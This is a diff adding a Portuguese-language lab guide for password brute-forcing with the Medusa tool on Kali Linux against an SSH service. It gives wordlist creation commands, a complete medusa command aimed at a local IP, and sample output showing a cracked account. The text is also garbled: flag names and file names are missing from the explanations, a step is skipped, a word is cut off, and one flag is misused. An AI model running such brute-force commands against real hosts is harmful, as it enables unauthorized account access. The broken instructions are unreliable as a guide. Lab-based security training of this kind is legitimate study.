@@ -1,0 +1,43 @@
+🔧 Requisitos do Projeto
+1. Ambiente
+• 	Kali Linux (bootável via USB ou máquina virtual)
+• 	Medusa (já vem instalado no Kali)
+• 	Um serviço alvo para teste (ex: SSH, FTP, HTTP, etc.)
+• 	Lista de usuários e senhas para o ataque
+
+🧪 Etapas do Experimento
+1. Inicialize o Kali Linux
+• 	Use um pendrive bootável ou uma VM com Kali Linux.
+• 	Certifique-se de estar conectado à rede local.
+2. Verifique se o Medusa está instalad
+
+medusa -h
+
+3. Escolha um serviço alvo
+Você pode usar uma máquina virtual com SSH ativo ou configurar um servidor FTP local. Exemplo: um servidor SSH rodando em .
+4. Crie listas de usuários e senhas
+Crie dois arquivos :
+• 	 com nomes de usuários
+• 	 com senhas comuns
+Exemplo:
+echo -e "admin\nuser\nroot" > users.txt
+echo -e "123456\nadmin\npassword" > passwords.txt
+medusa -h 192.168.0.100 -u users.txt -P passwords.txt -M ssh
+Explicação dos parâmetros:
+• 	: IP do alvo
+• 	: arquivo de usuários
+• 	: arquivo de senhas
+• 	: módulo (serviço) — pode ser , , , etc.
+6. Analise os resultados
+Medusa mostrará quais combinações de usuário/senha foram bem-sucedidas. Exemplo
+ACCOUNT FOUND: [ssh] Host: 192.168.0.100 User: admin Password: 123456
+
+
+
+
+
+
+
+
+
+
